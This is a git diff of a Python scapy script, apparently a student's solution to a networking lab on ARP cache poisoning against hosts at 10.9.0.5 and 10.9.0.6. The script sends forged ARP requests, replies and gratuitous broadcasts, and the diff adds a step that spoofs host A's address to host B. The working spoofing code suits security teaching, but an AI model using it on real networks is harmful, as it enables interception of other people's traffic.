@@ -1,11 +1,8 @@
 #!/usr/bin/python3
 
-
-# sysctl net.ipv4.ip_forward = 1
-
 from scapy.all import *
 
-# TASK 1A
+# TASK 1A - ARP Request (Fake B Mac to A)
 
 TARGET_IP = "10.9.0.5"
 FAKE_IP = "10.9.0.6"
@@ -21,13 +18,13 @@ arp.op = 1
 send(arp, verbose=False)
 print("TASK-1A Complete!!")
 
-# TASK 1B
+# TASK 1B: Arp Reply (Fake B Mac to A)
 
 arp.op = 2
 send(arp, verbose=False)
 print("TASK-1B Complete!!")
 
-# TASK 1C
+# TASK 1C: ARP Gratuitous Request (Fake B Mac to everybody)
 eth = Ether()
 eth.dst = "ff:ff:ff:ff:ff:ff"
 eth.src = MY_MAC
@@ -43,3 +40,15 @@ frame = eth / arp
 
 sendp(frame)
 print("TASK-1C Complete!!")
+
+# TASK 2
+# STEP1: ARP Request (FAKE A MAC to B)
+
+arp = ARP()
+arp.psrc = TARGET_IP
+arp.hwsrc = MY_MAC
+arp.pdst = FAKE_IP
+arp.hwdst = getmacbyip(TARGET_IP)
+arp.op = 1
+send(arp, verbose=False)
+print("TASK-2 STEP1 Complete!!")
